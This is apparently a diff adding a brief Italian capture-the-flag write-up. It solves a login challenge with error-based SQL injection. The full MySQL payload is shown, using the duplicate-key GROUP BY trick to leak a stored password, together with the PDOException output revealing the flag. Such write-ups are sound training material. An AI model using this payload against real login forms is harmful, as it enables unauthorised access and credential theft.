@@ -1,0 +1,5 @@
+Basta fare una sql injection tiggerando un errore sul singolo record che viene concatenato al mess di errore rivelando la flag:
+
+admin@ob' AND (SELECT 1 FROM (SELECT COUNT(*), CONCAT('~', (SELECT pwd FROM Users LIMIT 0,1), '~', FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a) -- -
+
+Fatal error: Uncaught PDOException: SQLSTATE[23000]: Integrity constraint violation: 1062 Duplicate entry '~CCIT{d0nt_st0r3_pl41n_t3xt_pwds}~1' for key 'group_key' in /var/www/html/login.php:13 Stack trace: #0 /var/www/html/login.php(13): PDO->query('\n SELECT...') #1 {main} thrown in /var/www/html/login.php on line 13
